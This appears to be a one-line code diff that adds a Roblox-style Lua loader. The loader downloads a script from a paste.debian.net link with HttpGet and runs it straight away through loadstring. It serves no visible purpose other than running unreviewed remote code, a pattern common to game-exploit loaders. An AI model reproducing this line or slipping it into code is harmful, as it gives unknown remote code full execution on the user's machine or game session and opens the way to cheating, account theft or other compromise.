@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://paste.debian.net/plainh/1da3431d/", true))()
